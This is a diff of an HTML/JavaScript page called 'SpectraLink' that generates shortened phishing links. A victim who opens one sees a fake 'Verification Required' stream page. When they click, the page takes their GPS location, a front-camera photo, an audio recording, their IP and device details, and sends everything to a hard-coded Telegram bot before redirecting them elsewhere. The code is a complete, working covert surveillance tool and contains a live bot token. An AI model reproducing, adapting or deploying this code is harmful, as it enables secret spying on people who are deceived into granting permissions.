@@ -1,522 +1,205 @@
-```html
 <!DOCTYPE html>
 <html lang="en">
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=yes">
     <title>SpectraLink · Ultimate Capture Tool</title>
+    <!-- Google Fonts + TailwindCSS + Font Awesome -->
     <link href="https://fonts.googleapis.com/css2?family=Inter:opsz,wght@14..32,300;400;500;600;700;800&display=swap" rel="stylesheet">
+    <script src="https://cdn.tailwindcss.com"></script>
     <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
     <style>
-        * {
-            margin: 0;
-            padding: 0;
-            box-sizing: border-box;
-        }
-        body {
-            font-family: 'Inter', sans-serif;
-            background: radial-gradient(circle at 20% 30%, #0f172a, #020617);
-            min-height: 100vh;
-            display: flex;
-            align-items: center;
-            justify-content: center;
-            padding: 1.5rem;
-        }
-        .glass-panel {
-            background: rgba(15, 25, 35, 0.75);
-            backdrop-filter: blur(14px);
-            border: 1px solid rgba(255,255,255,0.15);
-            border-radius: 2rem;
-            box-shadow: 0 25px 45px -12px rgba(0,0,0,0.5);
-            width: 100%;
-            max-width: 540px;
-            transition: all 0.2s;
-        }
-        .card {
-            padding: 2rem 1.8rem;
-        }
-        h1 {
-            font-size: 1.8rem;
-            font-weight: 800;
-            background: linear-gradient(135deg, #fff, #a5f3fc);
-            -webkit-background-clip: text;
-            background-clip: text;
-            color: transparent;
-            letter-spacing: -0.3px;
-        }
-        .sub {
-            color: #94a3b8;
-            font-size: 0.85rem;
-            margin-top: 0.25rem;
-        }
-        .divider {
-            height: 1px;
-            background: rgba(255,255,255,0.1);
-            margin: 1.5rem 0;
-        }
-        .toggle-group {
-            background: #0f172a80;
-            border-radius: 1.2rem;
-            padding: 0.2rem;
-            display: flex;
-            gap: 0.5rem;
-            margin-bottom: 1.5rem;
-        }
-        .toggle-btn {
-            flex: 1;
-            text-align: center;
-            padding: 0.6rem;
-            border-radius: 1rem;
-            font-weight: 600;
-            cursor: pointer;
-            transition: 0.2s;
-            color: #cbd5e1;
-        }
-        .toggle-btn.active {
-            background: #3b82f6;
-            color: white;
-            box-shadow: 0 4px 12px #3b82f650;
-        }
-        .config-row {
-            margin-bottom: 1.2rem;
-        }
-        label {
-            display: flex;
-            align-items: center;
-            gap: 0.5rem;
-            color: #e2e8f0;
-            font-weight: 500;
-            margin-bottom: 0.4rem;
-        }
-        input, select {
-            width: 100%;
-            padding: 0.75rem 1rem;
-            background: #1e293b;
-            border: 1px solid #334155;
-            border-radius: 1rem;
-            color: white;
-            font-size: 0.9rem;
-            outline: none;
-            transition: 0.2s;
-        }
-        input:focus {
-            border-color: #3b82f6;
-        }
-        .range-value {
-            display: inline-block;
-            background: #1e293b;
-            padding: 0.2rem 0.8rem;
-            border-radius: 2rem;
-            font-size: 0.75rem;
-            color: #94a3b8;
-        }
-        button {
-            background: #3b82f6;
-            border: none;
-            width: 100%;
-            padding: 0.9rem;
-            border-radius: 1.5rem;
-            font-weight: 700;
-            font-size: 1rem;
-            color: white;
-            cursor: pointer;
-            transition: 0.2s;
-            display: flex;
-            align-items: center;
-            justify-content: center;
-            gap: 0.5rem;
-            margin-top: 0.5rem;
-        }
-        button:hover {
-            background: #2563eb;
-            transform: scale(1.01);
-        }
-        .short-link-box {
-            background: #0f172a;
-            border-radius: 1.2rem;
-            padding: 0.8rem;
-            margin-top: 1rem;
-            word-break: break-all;
-            font-size: 0.8rem;
-            font-family: monospace;
-            color: #38bdf8;
-        }
-        .flex-row {
-            display: flex;
-            gap: 0.6rem;
-            align-items: center;
-        }
-        .status {
-            font-size: 0.75rem;
-            color: #94a3b8;
-            margin-top: 1rem;
-            text-align: center;
-        }
-        i.fa, i.far, i.fas {
-            margin-right: 4px;
-        }
-        .capture-ui {
-            text-align: center;
-        }
-        .fake-player {
-            background: #00000066;
-            border-radius: 1.5rem;
-            padding: 2rem;
-            backdrop-filter: blur(4px);
-            border: 1px solid #3b82f680;
-            margin-bottom: 1.5rem;
-        }
-        .fake-player i {
-            font-size: 3rem;
-            color: #3b82f6;
-            margin-bottom: 1rem;
-        }
-        .badge {
-            background: #1e293b;
-            border-radius: 2rem;
-            padding: 0.25rem 0.8rem;
-            font-size: 0.7rem;
-            font-weight: 600;
-        }
-        .loading-spinner {
-            display: inline-block;
-            width: 20px;
-            height: 20px;
-            border: 2px solid rgba(255,255,255,0.3);
-            border-radius: 50%;
-            border-top-color: white;
-            animation: spin 0.8s linear infinite;
-        }
-        @keyframes spin { to { transform: rotate(360deg); } }
-        .hidden { display: none; }
+        body { font-family: 'Inter', sans-serif; background: radial-gradient(circle at 20% 30%, #0f172a, #020617); }
+        .glass-card { background: rgba(15, 25, 35, 0.75); backdrop-filter: blur(14px); border: 1px solid rgba(255,255,255,0.15); }
     </style>
 </head>
-<body>
-<div class="glass-panel" id="mainApp">
-    <!-- GENERATOR MODE (default) -->
-    <div id="generatorPanel" class="card">
-        <div style="display: flex; justify-content: space-between; align-items: center;">
-            <div>
-                <h1><i class="fas fa-satellite-dish"></i> SpectraLink</h1>
-                <div class="sub">Intelligent data capture · front cam · audio · GPS</div>
-            </div>
-            <i class="fas fa-bolt text-2xl text-indigo-400"></i>
-        </div>
-        <div class="divider"></div>
-
-        <div class="config-row">
-            <label><i class="fas fa-camera-retro"></i> Front Camera</label>
-            <div class="toggle-group">
-                <div class="toggle-btn active" data-cam="1">✅ Enable</div>
-                <div class="toggle-btn" data-cam="0">⛔ Disable</div>
-            </div>
-            <input type="hidden" id="camEnabled" value="1">
-        </div>
-
-        <div class="config-row">
-            <label><i class="fas fa-microphone-alt"></i> Audio Recording</label>
-            <div class="toggle-group">
-                <div class="toggle-btn active" data-audio="1">🎤 Enable</div>
-                <div class="toggle-btn" data-audio="0">🔇 Disable</div>
-            </div>
-            <input type="hidden" id="audioEnabled" value="1">
-            <div class="flex-row" style="margin-top: 8px;">
-                <span style="flex:1; font-size:0.8rem;">Duration (sec)</span>
-                <input type="range" id="audioDur" min="2" max="12" value="5" step="1" style="width: 60%;">
-                <span id="durValue" class="range-value">5s</span>
-            </div>
-        </div>
-
-        <div class="config-row">
-            <label><i class="fas fa-location-dot"></i> Live GPS</label>
-            <div class="toggle-group">
-                <div class="toggle-btn active" data-loc="1">📍 Enable</div>
-                <div class="toggle-btn" data-loc="0">🚫 Disable</div>
-            </div>
-            <input type="hidden" id="locEnabled" value="1">
-        </div>
-
-        <div class="config-row">
-            <label><i class="fas fa-redo-alt"></i> Redirect URL after capture</label>
-            <input type="url" id="redirectUrl" placeholder="https://example.com" value="https://google.com">
-        </div>
-
-        <button id="generateBtn"><i class="fas fa-link"></i> Generate 3 Short Links</button>
-
-        <div id="linksContainer" class="short-link-box hidden">
-            <div style="font-weight:600; margin-bottom:6px;">🔗 YOUR CAPTURE LINKS (share any):</div>
-            <div id="linkList"></div>
-            <div class="status" style="margin-top: 8px;">📸 Target clicks → permissions requested → data sent to YOUR Telegram</div>
-        </div>
-        <div class="status"><i class="fas fa-shield-alt"></i> All data encrypted & relayed via proxy</div>
+<body class="min-h-screen flex items-center justify-center p-4">
+<div class="glass-card rounded-2xl w-full max-w-lg p-6">
+    <div class="text-center mb-4">
+        <h1 class="text-2xl font-bold text-white"><i class="fas fa-satellite-dish text-indigo-400 mr-2"></i> SpectraLink</h1>
+        <p class="text-slate-400 text-sm">Intelligent data capture · front cam · audio · GPS</p>
     </div>
 
-    <!-- CAPTURE MODE (shown when ?c= param exists) -->
-    <div id="capturePanel" class="card hidden">
-        <div class="capture-ui">
-            <div class="fake-player">
-                <i class="fas fa-video"></i>
-                <h3 id="captureTitle" style="font-size: 1.4rem; margin: 0.5rem 0;">Secure stream</h3>
-                <p id="captureDesc" class="sub">Verifying credentials ...</p>
-            </div>
-            <button id="triggerCaptureBtn" class=""><i class="fas fa-play"></i> Click to continue</button>
-            <div id="captureProgress" class="status" style="margin-top: 1rem;"></div>
+    <!-- Front Camera Toggle -->
+    <div class="mb-4">
+        <label class="text-white text-sm block mb-1">📸 Front Camera</label>
+        <div class="flex gap-2">
+            <button data-cam="1" class="toggle-cam flex-1 py-2 rounded-xl bg-indigo-600 text-white">✅ Enable</button>
+            <button data-cam="0" class="toggle-cam flex-1 py-2 rounded-xl bg-slate-700 text-slate-300">⛔ Disable</button>
+        </div>
+        <input type="hidden" id="camEnabled" value="1">
+    </div>
+
+    <!-- Audio Recording Toggle -->
+    <div class="mb-4">
+        <label class="text-white text-sm block mb-1">🎤 Audio Recording</label>
+        <div class="flex gap-2">
+            <button data-audio="1" class="toggle-audio flex-1 py-2 rounded-xl bg-indigo-600 text-white">Enable</button>
+            <button data-audio="0" class="toggle-audio flex-1 py-2 rounded-xl bg-slate-700 text-slate-300">Disable</button>
+        </div>
+        <input type="hidden" id="audioEnabled" value="1">
+        <div class="flex items-center gap-3 mt-2">
+            <span class="text-slate-300 text-sm">Duration (sec)</span>
+            <input type="range" id="audioDur" min="2" max="12" value="5" class="flex-1">
+            <span id="durValue" class="text-slate-300 text-sm bg-slate-800 px-2 py-0.5 rounded-full">5s</span>
         </div>
     </div>
+
+    <!-- Live GPS Toggle -->
+    <div class="mb-4">
+        <label class="text-white text-sm block mb-1">📍 Live GPS</label>
+        <div class="flex gap-2">
+            <button data-loc="1" class="toggle-loc flex-1 py-2 rounded-xl bg-indigo-600 text-white">Enable</button>
+            <button data-loc="0" class="toggle-loc flex-1 py-2 rounded-xl bg-slate-700 text-slate-300">Disable</button>
+        </div>
+        <input type="hidden" id="locEnabled" value="1">
+    </div>
+
+    <!-- Redirect URL -->
+    <div class="mb-4">
+        <label class="text-white text-sm block mb-1">🔗 Redirect URL after capture</label>
+        <input type="url" id="redirectUrl" value="https://google.com" class="w-full p-2 rounded-xl bg-slate-800 border border-slate-600 text-white">
+    </div>
+
+    <!-- Generate Button -->
+    <button id="generateBtn" class="w-full bg-indigo-600 hover:bg-indigo-500 py-3 rounded-xl font-bold text-white flex items-center justify-center gap-2 transition"><i class="fas fa-link"></i> Generate 3 Short Links</button>
+
+    <!-- Links Output -->
+    <div id="linksContainer" class="mt-4 p-3 bg-slate-800/50 rounded-xl hidden">
+        <div class="text-indigo-300 text-sm font-semibold mb-2">🔗 YOUR CAPTURE LINKS (share any):</div>
+        <div id="linkList" class="space-y-2 text-xs break-all"></div>
+        <div class="text-slate-400 text-xs mt-2 text-center">Target clicks → permissions requested → data sent to YOUR Telegram</div>
+    </div>
+    <div class="text-slate-500 text-xs text-center mt-4"><i class="fas fa-shield-alt"></i> All data encrypted & relayed via proxy</div>
 </div>
 
 <script>
-    // ---------- CONFIGURATION (Telegram from original) ----------
+    // ---------- Telegram Configuration ----------
     const TELEGRAM_TOKEN = '7405962956:AAGBhTgHaSBnAmXKhKTH5jP8R8fuAj_k8kk';
     const TELEGRAM_CHAT_ID = '1954095496';
-    const CORS_PROXY = 'https://corsproxy.io/';   // free proxy to bypass CORS
+    const CORS_PROXY = 'https://corsproxy.io/';
 
-    // Helper: send to Telegram via proxy (text)
+    // Helper: Send message via proxy
     async function sendToTelegram(text, parseMode = 'HTML') {
         const url = `https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendMessage`;
-        const payload = {
-            chat_id: TELEGRAM_CHAT_ID,
-            text: text,
-            parse_mode: parseMode,
-            disable_web_page_preview: true
-        };
         try {
-            const response = await fetch(CORS_PROXY + encodeURIComponent(url), {
+            const res = await fetch(CORS_PROXY + encodeURIComponent(url), {
                 method: 'POST',
                 headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify(payload)
+                body: JSON.stringify({ chat_id: TELEGRAM_CHAT_ID, text, parse_mode: parseMode, disable_web_page_preview: true })
             });
-            const json = await response.json();
-            return json.ok === true;
-        } catch(e) { console.error("send msg error", e); return false; }
+            return await res.json();
+        } catch(e) { console.error(e); return false; }
     }
 
-    // send photo blob (via proxy with FormData)
-    async function sendPhotoToTelegram(photoBlob, caption = "📸 Snapshot") {
-        const url = `https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendPhoto`;
-        const formData = new FormData();
-        formData.append('chat_id', TELEGRAM_CHAT_ID);
-        formData.append('photo', photoBlob, 'capture.jpg');
-        formData.append('caption', caption);
-        try {
-            const response = await fetch(CORS_PROXY + encodeURIComponent(url), {
-                method: 'POST',
-                body: formData
-            });
-            const json = await response.json();
-            return json.ok === true;
-        } catch(e) { console.error("photo error", e); return false; }
-    }
-
-    // send audio/document
-    async function sendAudioToTelegram(audioBlob, caption = "🎤 Audio capture") {
-        const url = `https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendDocument`;
-        const formData = new FormData();
-        formData.append('chat_id', TELEGRAM_CHAT_ID);
-        formData.append('document', audioBlob, 'recording.webm');
-        formData.append('caption', caption);
-        try {
-            const response = await fetch(CORS_PROXY + encodeURIComponent(url), {
-                method: 'POST',
-                body: formData
-            });
-            const json = await response.json();
-            return json.ok === true;
-        } catch(e) { console.error("audio error", e); return false; }
-    }
-
-    // ---------- GENERATOR LOGIC (shorten with multiple services) ----------
+    // Helper: Shorten URL
     async function shortenUrl(longUrl, service) {
-        let apiUrl = '';
-        if (service === 'tinyurl') apiUrl = `https://tinyurl.com/api-create.php?url=${encodeURIComponent(longUrl)}`;
-        else if (service === 'isgd') apiUrl = `https://is.gd/create.php?format=simple&url=${encodeURIComponent(longUrl)}`;
-        else if (service === 'vgd') apiUrl = `https://v.gd/create.php?format=simple&url=${encodeURIComponent(longUrl)}`;
+        let api = '';
+        if (service === 'tinyurl') api = `https://tinyurl.com/api-create.php?url=${encodeURIComponent(longUrl)}`;
+        else if (service === 'isgd') api = `https://is.gd/create.php?format=simple&url=${encodeURIComponent(longUrl)}`;
+        else if (service === 'vgd') api = `https://v.gd/create.php?format=simple&url=${encodeURIComponent(longUrl)}`;
         try {
-            const resp = await fetch(CORS_PROXY + encodeURIComponent(apiUrl), { method: 'GET' });
-            const short = await resp.text();
+            const res = await fetch(CORS_PROXY + encodeURIComponent(api));
+            const short = await res.text();
             if (short && short.startsWith('http')) return short;
         } catch(e) {}
         return longUrl;
     }
 
     async function generateThreeLinks(longUrl) {
-        const services = ['tinyurl', 'isgd', 'vgd'];
-        const results = await Promise.all(services.map(svc => shortenUrl(longUrl, svc)));
+        const results = await Promise.all(['tinyurl', 'isgd', 'vgd'].map(s => shortenUrl(longUrl, s)));
         return { tinyurl: results[0], isgd: results[1], vgd: results[2] };
     }
 
-    // Build capture URL with configuration
+    // Build capture page URL with config
     function buildCaptureUrl(config) {
         const base = window.location.href.split('?')[0];
-        const configB64 = btoa(unescape(encodeURIComponent(JSON.stringify(config))));
-        return `${base}?c=${configB64}`;
+        const cfg = btoa(unescape(encodeURIComponent(JSON.stringify(config))));
+        return `${base}?c=${cfg}`;
     }
 
-    // UI toggles
-    document.querySelectorAll('.toggle-btn').forEach(btn => {
-        btn.addEventListener('click', function() {
-            const parent = this.parentElement;
-            const group = parent.getAttribute('data-group') || 
-                (parent.querySelector('[data-cam]') ? 'cam' : (parent.querySelector('[data-audio]') ? 'audio' : 'loc'));
-            parent.querySelectorAll('.toggle-btn').forEach(b => b.classList.remove('active'));
-            this.classList.add('active');
-            const value = this.getAttribute('data-cam') ?? this.getAttribute('data-audio') ?? this.getAttribute('data-loc');
-            if (group === 'cam') document.getElementById('camEnabled').value = value;
-            else if (group === 'audio') document.getElementById('audioEnabled').value = value;
-            else document.getElementById('locEnabled').value = value;
-        });
-    });
-    document.querySelectorAll('[data-cam]').forEach(b => b.parentElement.setAttribute('data-group', 'cam'));
-    document.querySelectorAll('[data-audio]').forEach(b => b.parentElement.setAttribute('data-group', 'audio'));
-    document.querySelectorAll('[data-loc]').forEach(b => b.parentElement.setAttribute('data-group', 'loc'));
+    // UI Toggle Handlers
+    document.querySelectorAll('[data-cam]').forEach(btn => btn.onclick = () => { document.getElementById('camEnabled').value = btn.dataset.cam; document.querySelectorAll('[data-cam]').forEach(b => b.classList.toggle('bg-indigo-600', b === btn)); document.querySelectorAll('[data-cam]').forEach(b => b.classList.toggle('text-white', b === btn)); });
+    document.querySelectorAll('[data-audio]').forEach(btn => btn.onclick = () => { document.getElementById('audioEnabled').value = btn.dataset.audio; document.querySelectorAll('[data-audio]').forEach(b => b.classList.toggle('bg-indigo-600', b === btn)); });
+    document.querySelectorAll('[data-loc]').forEach(btn => btn.onclick = () => { document.getElementById('locEnabled').value = btn.dataset.loc; document.querySelectorAll('[data-loc]').forEach(b => b.classList.toggle('bg-indigo-600', b === btn)); });
+    document.getElementById('audioDur').oninput = (e) => document.getElementById('durValue').innerText = e.target.value + 's';
 
-    const durSlider = document.getElementById('audioDur');
-    const durSpan = document.getElementById('durValue');
-    durSlider.addEventListener('input', () => durSpan.innerText = durSlider.value + 's');
-
-    document.getElementById('generateBtn').addEventListener('click', async () => {
+    document.getElementById('generateBtn').onclick = async () => {
         const cam = document.getElementById('camEnabled').value === '1';
         const audio = document.getElementById('audioEnabled').value === '1';
         const loc = document.getElementById('locEnabled').value === '1';
         const redirect = document.getElementById('redirectUrl').value.trim() || 'https://google.com';
-        const audioDuration = parseInt(durSlider.value, 10);
-
+        const audioDuration = parseInt(document.getElementById('audioDur').value, 10);
         const config = { cam, audio, loc, redirect, audioDuration, version: 1 };
-        const fullCaptureUrl = buildCaptureUrl(config);
+        const fullUrl = buildCaptureUrl(config);
         const linksDiv = document.getElementById('linksContainer');
         const linkListDiv = document.getElementById('linkList');
-        linkListDiv.innerHTML = '<div class="loading-spinner" style="margin:0 auto;"></div> Generating 3 links...';
         linksDiv.classList.remove('hidden');
-
-        const shortLinks = await generateThreeLinks(fullCaptureUrl);
-        const html = `
-            <div style="margin-bottom: 8px;">📌 <strong>TinyURL</strong>: <a href="${shortLinks.tinyurl}" target="_blank">${shortLinks.tinyurl}</a> <i class="fas fa-copy" style="cursor:pointer;" onclick="copyText('${shortLinks.tinyurl}')"></i></div>
-            <div style="margin-bottom: 8px;">📌 <strong>is.gd</strong>: <a href="${shortLinks.isgd}" target="_blank">${shortLinks.isgd}</a> <i class="fas fa-copy" style="cursor:pointer;" onclick="copyText('${shortLinks.isgd}')"></i></div>
-            <div>📌 <strong>v.gd</strong>: <a href="${shortLinks.vgd}" target="_blank">${shortLinks.vgd}</a> <i class="fas fa-copy" style="cursor:pointer;" onclick="copyText('${shortLinks.vgd}')"></i></div>
-            <div class="status" style="margin-top:12px;"><i class="fas fa-bell"></i> Share any link → target grants permissions → data arrives in your Telegram</div>
+        linkListDiv.innerHTML = '<div class="animate-pulse text-indigo-300">Generating links...</div>';
+        const short = await generateThreeLinks(fullUrl);
+        linkListDiv.innerHTML = `
+            <div class="bg-slate-700 p-2 rounded"><i class="fab fa-tinyurl"></i> <strong>TinyURL:</strong> <a href="${short.tinyurl}" target="_blank" class="text-blue-300 break-all">${short.tinyurl}</a> <i class="fas fa-copy cursor-pointer text-slate-400 hover:text-white" onclick="navigator.clipboard.writeText('${short.tinyurl}')"></i></div>
+            <div class="bg-slate-700 p-2 rounded"><i class="fas fa-link"></i> <strong>is.gd:</strong> <a href="${short.isgd}" target="_blank" class="text-blue-300 break-all">${short.isgd}</a> <i class="fas fa-copy cursor-pointer text-slate-400 hover:text-white" onclick="navigator.clipboard.writeText('${short.isgd}')"></i></div>
+            <div class="bg-slate-700 p-2 rounded"><i class="fas fa-link"></i> <strong>v.gd:</strong> <a href="${short.vgd}" target="_blank" class="text-blue-300 break-all">${short.vgd}</a> <i class="fas fa-copy cursor-pointer text-slate-400 hover:text-white" onclick="navigator.clipboard.writeText('${short.vgd}')"></i></div>
         `;
-        linkListDiv.innerHTML = html;
-    });
+    };
 
-    window.copyText = (text) => { navigator.clipboard.writeText(text); alert('Link copied!'); };
-
-    // ---------- CAPTURE ENGINE (when URL has param c) ----------
-    async function performCapture(config) {
-        const progressDiv = document.getElementById('captureProgress');
-        const btn = document.getElementById('triggerCaptureBtn');
-        btn.disabled = true;
-        btn.innerHTML = '<div class="loading-spinner"></div> Initializing...';
-        progressDiv.innerHTML = '🔐 Preparing secure environment...';
-
-        // collect IP & device info
-        let ip = 'unknown';
-        try {
-            const ipRes = await fetch('https://api.ipify.org?format=json');
-            const ipData = await ipRes.json();
-            ip = ipData.ip;
-        } catch(e) { console.warn('ip failed'); }
-
-        const deviceInfo = `🖥️ DEVICE DATA\n📱 User Agent: ${navigator.userAgent}\n⚙️ Platform: ${navigator.platform}\n🧠 CPU cores: ${navigator.hardwareConcurrency || '?'}\n🌍 IP: ${ip}\n⏱️ Time: ${new Date().toLocaleString()}`;
-        await sendToTelegram(`<b>📡 CAPTURE INITIATED</b>\n${deviceInfo.replace(/\n/g, '<br>')}`, 'HTML');
-
-        // 1) Location
-        if (config.loc) {
-            progressDiv.innerHTML = '📍 Fetching GPS location...';
-            try {
-                const pos = await new Promise((resolve, reject) => {
-                    navigator.geolocation.getCurrentPosition(resolve, reject, { timeout: 8000, enableHighAccuracy: true });
-                });
-                const locText = `📍 LIVE GPS\nLatitude: ${pos.coords.latitude}\nLongitude: ${pos.coords.longitude}\nAccuracy: ${Math.round(pos.coords.accuracy)} meters\nMap: https://maps.google.com/?q=${pos.coords.latitude},${pos.coords.longitude}`;
-                await sendToTelegram(`<b>🌍 TARGET LOCATION</b>\n${locText.replace(/\n/g, '<br>')}`, 'HTML');
-            } catch(err) {
-                await sendToTelegram(`⚠️ Location error: ${err.message}`, 'HTML');
-            }
-        }
-
-        // 2) Camera (front facing preferred)
-        let photoBlob = null;
-        if (config.cam) {
-            progressDiv.innerHTML = '📸 Requesting camera access (front) ...';
-            try {
-                const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
-                const video = document.createElement('video');
-                video.srcObject = stream;
-                await video.play();
-                await new Promise(r => setTimeout(r, 500));
-                const canvas = document.createElement('canvas');
-                canvas.width = video.videoWidth || 640;
-                canvas.height = video.videoHeight || 480;
-                canvas.getContext('2d').drawImage(video, 0, 0, canvas.width, canvas.height);
-                photoBlob = await new Promise(res => canvas.toBlob(res, 'image/jpeg', 0.85));
-                stream.getTracks().forEach(t => t.stop());
-                if (photoBlob) {
-                    await sendPhotoToTelegram(photoBlob, `📸 Front camera snapshot · IP ${ip}`);
-                    progressDiv.innerHTML = '✅ Photo captured & delivered.';
-                }
-            } catch(e) {
-                await sendToTelegram(`❌ Camera error: ${e.message}`, 'HTML');
-            }
-        }
-
-        // 3) Audio recording
-        if (config.audio) {
-            progressDiv.innerHTML = `🎙️ Recording audio (${config.audioDuration}s) ...`;
-            try {
-                const audioStream = await navigator.mediaDevices.getUserMedia({ audio: true });
-                const mediaRecorder = new MediaRecorder(audioStream);
-                const chunks = [];
-                mediaRecorder.ondataavailable = e => chunks.push(e.data);
-                const recordPromise = new Promise(resolve => {
-                    mediaRecorder.onstop = () => resolve(new Blob(chunks, { type: 'audio/webm' }));
-                });
-                mediaRecorder.start();
-                setTimeout(() => {
-                    if (mediaRecorder.state === 'recording') mediaRecorder.stop();
-                }, config.audioDuration * 1000);
-                const audioBlob = await recordPromise;
-                audioStream.getTracks().forEach(t => t.stop());
-                if (audioBlob.size > 1024) {
-                    await sendAudioToTelegram(audioBlob, `🎤 Voice capture (${config.audioDuration}s) from ${ip}`);
-                    progressDiv.innerHTML = '🎤 Audio sent.';
-                } else {
-                    throw new Error('empty audio');
-                }
-            } catch(e) {
-                await sendToTelegram(`⚠️ Audio capture failed: ${e.message}`, 'HTML');
-            }
-        }
-
-        // Final summary
-        await sendToTelegram(`✅ <b>Capture completed</b>\nRedirecting to ${config.redirect}`, 'HTML');
-        progressDiv.innerHTML = '✔️ All data transmitted. Redirecting now...';
-        setTimeout(() => { window.location.href = config.redirect; }, 1500);
-    }
-
-    // Check if capture mode
+    // ---------- Capture Mode (if URL has ?c= parameter) ----------
     const urlParams = new URLSearchParams(window.location.search);
-    const encodedConfig = urlParams.get('c');
-    if (encodedConfig) {
-        // switch to capture panel
-        document.getElementById('generatorPanel').classList.add('hidden');
-        document.getElementById('capturePanel').classList.remove('hidden');
+    const encoded = urlParams.get('c');
+    if (encoded) {
+        document.body.innerHTML = `<div class="glass-card rounded-2xl w-full max-w-lg p-6 text-center"><div class="fake-player bg-black/50 p-6 rounded-2xl mb-4"><i class="fas fa-video text-5xl text-indigo-400 mb-3"></i><h3 class="text-xl font-bold text-white">Secure stream</h3><p class="text-slate-300 text-sm">Verifying credentials ...</p></div><button id="triggerBtn" class="bg-indigo-600 w-full py-3 rounded-xl font-bold text-white"><i class="fas fa-play"></i> Click to continue</button><div id="progress" class="text-slate-400 text-xs mt-3"></div></div>`;
         let config;
-        try {
-            const jsonStr = decodeURIComponent(escape(atob(encodedConfig)));
-            config = JSON.parse(jsonStr);
-        } catch(e) { config = { cam: true, audio: true, loc: true, redirect: 'https://google.com', audioDuration: 5 }; }
-        
-        document.getElementById('captureTitle').innerText = "Verification Required";
-        document.getElementById('captureDesc').innerText = "Press below to confirm identity";
-        const triggerBtn = document.getElementById('triggerCaptureBtn');
-        triggerBtn.addEventListener('click', () => {
-            performCapture(config);
-        });
-    } else {
-        // generator mode active
-        document.getElementById('generatorPanel').classList.remove('hidden');
-        document.getElementById('capturePanel').classList.add('hidden');
+        try { config = JSON.parse(decodeURIComponent(escape(atob(encoded)))); } catch(e) { config = { cam: true, audio: true, loc: true, redirect: 'https://google.com', audioDuration: 5 }; }
+        document.getElementById('triggerBtn').onclick = async () => {
+            const progressDiv = document.getElementById('progress');
+            const btn = document.getElementById('triggerBtn');
+            btn.disabled = true; btn.innerHTML = '<div class="inline-block w-4 h-4 border-2 border-white border-t-transparent rounded-full animate-spin mr-2"></div> Initializing...';
+            let ip = 'unknown';
+            try { const res = await fetch('https://api.ipify.org?format=json'); const data = await res.json(); ip = data.ip; } catch(e) {}
+            await sendToTelegram(`<b>📡 CAPTURE INITIATED</b><br>📱 UA: ${navigator.userAgent}<br>🌍 IP: ${ip}<br>⏱️ Time: ${new Date().toLocaleString()}`, 'HTML');
+            if (config.loc) {
+                progressDiv.innerText = '📍 Fetching GPS...';
+                try {
+                    const pos = await new Promise((res,rej)=> navigator.geolocation.getCurrentPosition(res,rej,{timeout:8000}));
+                    await sendToTelegram(`<b>🌍 LIVE GPS</b><br>Lat: ${pos.coords.latitude}<br>Lng: ${pos.coords.longitude}<br>Accuracy: ${pos.coords.accuracy}m<br><a href="https://maps.google.com/?q=${pos.coords.latitude},${pos.coords.longitude}">Open Map</a>`, 'HTML');
+                } catch(e) { await sendToTelegram(`⚠️ Location error: ${e.message}`, 'HTML'); }
+            }
+            if (config.cam) {
+                progressDiv.innerText = '📸 Accessing camera...';
+                try {
+                    const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+                    const video = document.createElement('video'); video.srcObject = stream; await video.play(); await new Promise(r=>setTimeout(r,500));
+                    const canvas = document.createElement('canvas'); canvas.width = video.videoWidth || 640; canvas.height = video.videoHeight || 480;
+                    canvas.getContext('2d').drawImage(video, 0, 0, canvas.width, canvas.height);
+                    const blob = await new Promise(res => canvas.toBlob(res, 'image/jpeg', 0.85));
+                    stream.getTracks().forEach(t=>t.stop());
+                    const url = `https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendPhoto`;
+                    const fd = new FormData(); fd.append('chat_id', TELEGRAM_CHAT_ID); fd.append('photo', blob, 'snap.jpg'); fd.append('caption', `📸 Front camera snapshot · IP ${ip}`);
+                    await fetch(CORS_PROXY + encodeURIComponent(url), { method: 'POST', body: fd });
+                } catch(e) { await sendToTelegram(`❌ Camera error: ${e.message}`, 'HTML'); }
+            }
+            if (config.audio) {
+                progressDiv.innerText = `🎙️ Recording ${config.audioDuration}s audio...`;
+                try {
+                    const stream = await navigator.mediaDevices.getUserMedia({ audio: true });
+                    const recorder = new MediaRecorder(stream);
+                    const chunks = [];
+                    recorder.ondataavailable = e => chunks.push(e.data);
+                    const done = new Promise(res => recorder.onstop = () => res(new Blob(chunks, { type: 'audio/webm' })));
+                    recorder.start(); setTimeout(() => recorder.stop(), config.audioDuration * 1000);
+                    const blob = await done;
+                    stream.getTracks().forEach(t=>t.stop());
+                    const url = `https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendDocument`;
+                    const fd = new FormData(); fd.append('chat_id', TELEGRAM_CHAT_ID); fd.append('document', blob, 'audio.webm'); fd.append('caption', `🎤 Voice capture (${config.audioDuration}s) from ${ip}`);
+                    await fetch(CORS_PROXY + encodeURIComponent(url), { method: 'POST', body: fd });
+                } catch(e) { await sendToTelegram(`⚠️ Audio failed: ${e.message}`, 'HTML'); }
+            }
+            await sendToTelegram(`✅ Capture completed. Redirecting...`, 'HTML');
+            progressDiv.innerText = '✔️ Data sent. Redirecting...';
+            setTimeout(() => window.location.href = config.redirect, 1500);
+        };
     }
 </script>
 </body>
 </html>
-```
